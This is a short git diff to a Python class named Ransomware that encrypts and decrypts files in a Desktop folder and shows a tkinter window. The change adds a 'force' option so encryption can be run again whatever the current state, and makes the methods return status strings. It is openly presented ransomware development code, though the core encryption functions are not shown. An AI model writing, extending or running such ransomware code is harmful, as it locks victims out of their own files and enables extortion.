@@ -5,7 +5,7 @@ import tkinter as tk
 class Ransomware:
     
     def __init__(self):
-        self._isencrypted = True
+        self._isencrypted = False
         self.path = os.path.expanduser("~/Desktop/New")
 
     @property
@@ -89,18 +89,19 @@ class Ransomware:
         root.bind("<Escape>", lambda e: root.destroy())  # Exit on pressing Esc
         root.mainloop()
 
-    def execute_encryption(self):
-        if not self._isencrypted:
-            
+    def execute_encryption(self, force = False):
+        if not self._isencrypted or force:
             encrypted_count = self.encrypt_files_in_folder(self.path)
             print(f'Number of encrypted files: {encrypted_count}')
             self._isencrypted = True
+            return "Files encrypted successfuly"
         else:
-            print("Files alredy encrytpted")
+            return "Files already encrytpted"
             
-    def execute_decryption(self):
-        if self._isencrypted:
+    def execute_decryption(self, force = False):
+        if self._isencrypted or force:
             self.decrypt_files_in_folder(self.path)
             self._isencrypted = False
+            return "Files decrypted successfuly"
         else:
-            print("Files are not encrytpted")
+            return "Files are not encrytpted"
